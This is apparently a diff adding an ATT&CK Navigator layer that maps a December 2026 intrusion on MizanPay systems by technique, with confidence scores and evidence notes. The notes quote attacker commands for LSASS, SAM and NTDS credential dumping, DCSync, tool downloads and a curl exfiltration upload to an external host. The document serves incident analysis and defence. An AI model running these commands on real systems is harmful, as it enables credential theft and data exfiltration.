@@ -1,0 +1,1834 @@
+{
+  "name": "AIR-DS-2026-001 — ARTEX / Mizan Chain TTPs",
+  "versions": {
+    "attack": "15",
+    "navigator": "4.9.2",
+    "layer": "4.5"
+  },
+  "domain": "enterprise-attack",
+  "description": "Consolidated TTP list mapping the ARTEX / Mizan Chain intrusion (2026-12-06T18:46Z → 2026-12-07T00:05Z). Generated from ttps.md. Score/colour reflect evidence confidence: 100=corroborated, 75=directly observed, 50=attempted/failed, 25=inference, 0=negative/benign (disabled).",
+  "filters": {
+    "platforms": [
+      "Windows",
+      "Linux",
+      "macOS",
+      "IaaS",
+      "SaaS",
+      "Office 365",
+      "Azure AD",
+      "Containers",
+      "Network",
+      "PRE"
+    ]
+  },
+  "sorting": 0,
+  "layout": {
+    "layout": "side",
+    "aggregateFunction": "average",
+    "showID": false,
+    "showName": true,
+    "showAggregateScores": false,
+    "countUnscored": false,
+    "expandedScore": false
+  },
+  "hideDisabled": false,
+  "techniques": [
+    {
+      "techniqueID": "T1003.001",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] OS Credential Dumping: LSASS Memory. `comsvcs.dll MiniDump` / `MiniDumpWriteDump` on dc01/web01/ws02; `lsass.dmp` 181,334,899 B (`DF-46`; F2/F5/F15).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1003.002",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] OS Credential Dumping: SAM. `reg save hklm\\sam` / `esentutl /y /vss …\\config\\SAM` (`DF-46`; F5/F15).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1003.003",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] OS Credential Dumping: NTDS. `ntdsutil ifm create full`; `ntds.dit` **100,663,296 B** exfiltrated via web shell (`NF-08`, `DF-46`; F5/F8).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1003.004",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] OS Credential Dumping: LSA Secrets. `reg save hklm\\security` (`DF-46`; F5).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1003.005",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] OS Credential Dumping: Cached Domain Credentials. `mk.exe lsadump::cache` on ws02 (F5).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1003.006",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] OS Credential Dumping: DCSync. 4662 replication; **remote** attempts failed (RPC 1825) but **local SYSTEM DCSync on dc01 succeeded** for `krbtgt` + `adm.r.cruz` (`DF-48`; F4/F20; D-09).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1005",
+      "tactic": "collection",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Data from Local System. NTDS.dit/IFM, SAM/SECURITY/SYSTEM, `lsass.dmp`, NTUSER/browser/RDP cache artifacts (`DF-46`; F5/F8).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1007",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] System Service Discovery. `sc query spooler`, `sc \\\\dc01 query type= service state= active`, `wmic service get name,pathname,startname,state`, `Get-Service adfssrv,AzureADConnect*,ADSync*` (web01/dc01/fs01; F2/F12; `DF-43`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1016",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] System Network Configuration Discovery. `ifconfig.me/ip` external-IP check via egress proxy (`DF-38`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1018",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Remote System Discovery. `getent hosts`, `nc -z` to dc01/k8s nodes (`NF-05`, `DF-08`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1020",
+      "tactic": "exfiltration",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Automated Exfiltration. `p.sh` DB dump → `tar`+`base64` → 18,000-byte split parts for automated staging (`DF-02`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1021",
+      "tactic": "lateral-movement",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Remote Services (LDAP/WinRM/WMI). `ld.py` binds to dc01:636; WinRM/WMI streams; `Invoke-Command` (F3/F15).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1021.001",
+      "tactic": "lateral-movement",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Remote Services: RDP. Interactive side-session ws01→fs01 as `MIZAN\\adm.r.cruz` (`Security.evtx` 4624 `LogonType=10`) 20:39:17Z (`DF-56`, `MF-22`; C-35).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1021.002",
+      "tactic": "lateral-movement",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Remote Services: SMB/Windows Admin Shares. `net use \\\\web01\\C$`, `net use R: \\\\10.10.1.10\\artx`, `sc \\\\dc01 query`; attacker-created share `artx` (Everyone,READ) (`DF-46`; F2/F6).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1021.006",
+      "tactic": "lateral-movement",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Remote Services: Windows Remote Management. dc01 Amcache `wsmprovhost.exe` 2026-12-07T00:00:19 + Prefetch `WSMPROVHOST` (F15).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1027",
+      "tactic": "defense-evasion",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Obfuscated Files or Information. base64-encoded `pth.bat`; `mk2`/`mkx` and C# `MiniDumpWriteDump` recompiles to evade AV (F12).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1033",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] System Owner/User Discovery. `whoami`, `whoami /groups` (F2).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1036",
+      "tactic": "defense-evasion",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Masquerading. Tools renamed `mk.exe`→`mk2.exe`→`mkx.exe`/`mk_cp0.exe`; IT-task names on ws01 (F12).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1039",
+      "tactic": "collection",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Data from Network Shared Drive. Treasury/Finance/HR/IT/Projects shares harvested from fs01 (`DF-52`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1041",
+      "tactic": "exfiltration",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Exfiltration Over C2 Channel. ~179 MiB served at the AppGW/IIS edge (141.6 MiB on the wire); NTDS.dit 100 MB via `f.ASHX` (`NF-08`, `NF-09`, `DF-46`; F8).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1046",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Network Service Discovery. `hs.sh` `/dev/tcp` scanner; lnx01 port sweep of `10.10.3.0/24` incl. kubelet `10250` (`NF-04`, `DF-09`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1047",
+      "tactic": "execution",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Windows Management Instrumentation. Web-shell/RunCommand WMI abuse: `wmic os get Caption,Version,OSArchitecture`, `wmic service get name,pathname,startname,state`, `([wmiclass]'Win32_Process').Create($c)` and `([wmiclass]'Win32_ShadowCopy').Create(...)` (web01/dc01/ws02; F2/F5; `DF-21`, `DF-46`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1048",
+      "tactic": "exfiltration",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Exfiltration Over Alternative Protocol. MDE “Remote exfiltration activity” detections on lnx01 (detection naming) (F13).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1053.005",
+      "tactic": "execution",
+      "score": 0,
+      "color": "#8b8b8b",
+      "comment": "[neg] Scheduled Task/Job: Scheduled Task. ws01 `\\IT\\*` tasks (`Patch Saturday reminder`, `Disk space report`, `GPO report`) — **resolved benign** (`r.cruz` automation) (F6).",
+      "enabled": false,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "neg"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1057",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Process Discovery. `tasklist` (piped to `findstr /i mimi`), `tasklist /fi \"imagename eq lsass.exe\"`, `(Get-Process lsass).Id` (web01/dc01/ws02; F5; `DF-46`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1059.001",
+      "tactic": "execution",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Command and Scripting Interpreter: PowerShell. RunCommand `scriptNN.ps1` executed as `MIZAN\\SYSTEM` fleet-wide; ca01/dc01/fs01 operator playbooks (`DF-43`, `DF-47`, `DF-51`; F5/F12).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1059.003",
+      "tactic": "execution",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Command and Scripting Interpreter: Windows Command Shell. Web-shell `cmd /c` and `pth.bat` (`DF-20`; F2).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1059.004",
+      "tactic": "execution",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Command and Scripting Interpreter: Unix Shell. `sh /tmp/pl.sh`, `bash -c`, and `COPY … FROM PROGRAM 'sh -c \"…\"'` on lnx01 (`DF-01`, `DF-02`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1059.005",
+      "tactic": "execution",
+      "score": 25,
+      "color": "#8fbf5f",
+      "comment": "[infer] Command and Scripting Interpreter: Visual Basic. VBS/payload strings resident in host memory on CA/workstation hosts — tooling presence, not proven local execution (`MF-17`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "infer"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1068",
+      "tactic": "privilege-escalation",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Exploitation for Privilege Escalation. PostgreSQL `COPY FROM PROGRAM` → `postgres`; GodPotato (`gp.exe`)/JuicyPotato (`jp.exe`)/EfsPotato/SpoofPrnt (`ps.exe`) on web01 (F3/F13).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1069.001",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Permission Groups Discovery: Local Groups. `net localgroup Administrators` from the web shell (`sh.ASHX`); `whoami /groups` (web01; F2; `DF-20`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1069.002",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Permission Groups Discovery: Domain Groups. `ld.py` group queries (Domain Admins, Enterprise Admins, …) (F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1070",
+      "tactic": "defense-evasion",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Indicator Removal. Probe pod `pentest-hijack-check` repeatedly created/deleted; RunCommand extension state deleted/empty; operator markers (`DF-06`; F22/F24).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1071.001",
+      "tactic": "command-and-control",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Application Layer Protocol: Web Protocols. HTTPS to `artex.agenticir.si` (37.27.52.19) from lnx01/k8s02/web01; `curl POST …/api/workspace/upload?path=…/exfil` (`NF-06`, `DF-38`; F8/F12).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1074.001",
+      "tactic": "collection",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Data Staged: Local Data Staging. `sec/*.b64`, `C:\\Temp\\artx`, `C:\\Temp\\loot\\ws02`, `C:\\CorpData`, `C:\\Temp\\artex_stage`, `C:\\Temp\\i267` (`DF-52`; F3/F16).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078",
+      "tactic": "initial-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Valid Accounts. Use of legitimate accounts `svc_settle`, `adm.r.cruz`, `helpdesk.temp`, `svc_deploy` and service principal `MizanPay-Deploy` (F4/F7).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1078.002",
+      "tactic": "initial-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Valid Accounts: Domain Accounts. `adm.r.cruz` used for PKINIT / pass-the-ticket; DCSync executed as SYSTEM on dc01 (F4; `DF-42`, `DF-47`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.002",
+      "tactic": "privilege-escalation",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Valid Accounts: Domain Accounts. `adm.r.cruz` used for PKINIT / pass-the-ticket; DCSync executed as SYSTEM on dc01 (F4; `DF-42`, `DF-47`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.004",
+      "tactic": "initial-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Valid Accounts: Cloud Accounts. `helpdesk.temp` (password harvested from AD `Description`) logged in from `37.27.52.19`; `adm.r.cruz` used for Entra escalation (F25; `DF-51`, `DF-53`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.004",
+      "tactic": "privilege-escalation",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Valid Accounts: Cloud Accounts. `helpdesk.temp` (password harvested from AD `Description`) logged in from `37.27.52.19`; `adm.r.cruz` used for Entra escalation (F25; `DF-51`, `DF-53`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1082",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] System Information Discovery. `systeminfo` (piped to `findstr /B` for `OS Name`/`OS Version`) and `wmic os get Caption,Version,OSArchitecture` via the web shell (web01; F2; `DF-20`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1083",
+      "tactic": "discovery",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] File and Directory Discovery. `find /opt/mizan-deploy`, `findstr`, `ls -la /keys`; pod route traversal probes (`DF-29`, `DF-52`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1087.002",
+      "tactic": "discovery",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Account Discovery: Domain Account. `/tmp/ld.py` LDAP queries; Defender `IdentityQueryEvents` (`AllObjects/AllComputers/AllAccounts/AllGroups/AllUsers`) vs dc01 (`NF-05`, `DF-08`; F3/F25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1087.004",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Account Discovery: Cloud Account. Graph `/users/delta()`, `/directoryRoles` + members (`DF-54`; F25/F27).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1090",
+      "tactic": "command-and-control",
+      "score": 50,
+      "color": "#d9b400",
+      "comment": "[att] Proxy. Odd-port C2/proxy probing (3128=squid, 8118=privoxy) to `37.27.52.19`; egress-proxy abuse (`NF-13`, `DF-37`, `DF-38`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "att"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1095",
+      "tactic": "command-and-control",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Non-Application Layer Protocol. Kubelet API `10250` exec channel (F3; `NF-10`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1098.001",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Account Manipulation: Additional Cloud Credentials. Credential `pentest-i251` added to `SIM-Vendor` app; new Entra app secret minted 23:24:43Z (2-year lifetime) on fs01 (`DF-53`; F25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1098.003",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Account Manipulation: Additional Cloud Roles. `Helpdesk Temp` and `Renzon Cruz (admin)` added to **Global Administrator** outside PIM (F7/F25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1102",
+      "tactic": "command-and-control",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Web Service. Web shell (`f/put/sh.ASHX`) used as the C2/command channel (F1).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1105",
+      "tactic": "command-and-control",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Ingress Tool Transfer. `curl -o C:\\artx\\pp.jpg`; download of `mk*.exe`/`Rubeus.exe`/`Certify.exe` from `…/CUS-777777/`; `lib.tgz` fetch (`NF-06`, `DF-41`; F1/F12).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1106",
+      "tactic": "execution",
+      "score": 25,
+      "color": "#8fbf5f",
+      "comment": "[infer] Native API. RunCommand/payload execution via native APIs; process tree `RunCommandExte → cmd → powershell` (`MF-14b`, `MF-22`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "infer"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1110.001",
+      "tactic": "initial-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Brute Force: Password Guessing. 21,169 of 21,170 `POST /api/login` calls returned 401; `/admin/Default.aspx` returned 200 21,167× (`NF-15`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1110.003",
+      "tactic": "initial-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Brute Force: Password Spraying. Spray from `37.27.52.19` (`curl/7.88.1`, `Python-urllib/3.12`) across `e.costa`, `adm.r.cruz`, `cloudadmin`, `helpdesk.temp`, `r.cruz` (F25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1110.004",
+      "tactic": "initial-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Brute Force: Credential Stuffing. Same spray wave — `e.costa` 99×`50126` then `50053` account lockout (F25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1114",
+      "tactic": "collection",
+      "score": 0,
+      "color": "#8b8b8b",
+      "comment": "[neg] Email Collection. **Not observed** — no mailbox forwarding / inbox rule (`m365-exchange/mailboxes.json` all `ForwardingSmtpAddress=null`) (F26).",
+      "enabled": false,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "neg"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1119",
+      "tactic": "collection",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Automated Collection. `base64 -w0 sec/*.txt` loop over all secrets on lnx01; automated Graph enumeration loop (`DF-54`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1135",
+      "tactic": "discovery",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Network Share Discovery. `net view \\\\10.10.1.15` → fs01 `Finance/HR/IT/Projects/Treasury`; `net share artx` creation (`DF-43`, `DF-46`, `DF-56`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1136.003",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Create Account: Cloud Account. Backdoor application + service principal `pentest-i200-test` created by `helpdesk.temp` (F7/F25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1140",
+      "tactic": "defense-evasion",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Deobfuscate/Decode Files or Information. `base64 -d /tmp/ld.b64` → `/tmp/ld.py` on lnx01; PowerShell `-EncodedCommand` decoded at runtime; base64 `pth.bat` (F2/F12; `DF-08`, `DF-20`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1190",
+      "tactic": "initial-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Exploit Public-Facing Application. SQLi in `Track.aspx?ref=` (MizanPay portal); PostgreSQL `COPY … FROM PROGRAM` RCE on lnx01; KYC upload `.jpg`/`.ASHX` extension-filter bypass (`NF-01`, `NF-03`; `DF-25`, `DF-26`; F1/F3/F23).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1195.002",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Supply Chain Compromise: Software Supply Chain. Same registry tag re-point of the production payments image; 4 poisoned pushes 23:02–23:37Z re-pulled by node containerd (`DF-32`; F22).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1213",
+      "tactic": "collection",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Data from Information Repositories. k8s payment secrets; LDAP directory dump `/tmp/artx_all.txt` (`DF-05`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1213.002",
+      "tactic": "collection",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Data from Information Repositories: SharePoint/Email. SharePoint/OneDrive sites + drives enumerated and **CEO mailbox hunt** via Graph token (`DF-54`; F12/F26).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1218.011",
+      "tactic": "defense-evasion",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] System Binary Proxy Execution: Rundll32. `rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump <lsass-pid> …` used to dump LSASS on dc01/web01/ws02 (F5; `DF-46`; [MDE: *Suspicious access to LSASS service*]).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1222",
+      "tactic": "defense-evasion",
+      "score": 100,
+      "color": "#a12c2c",
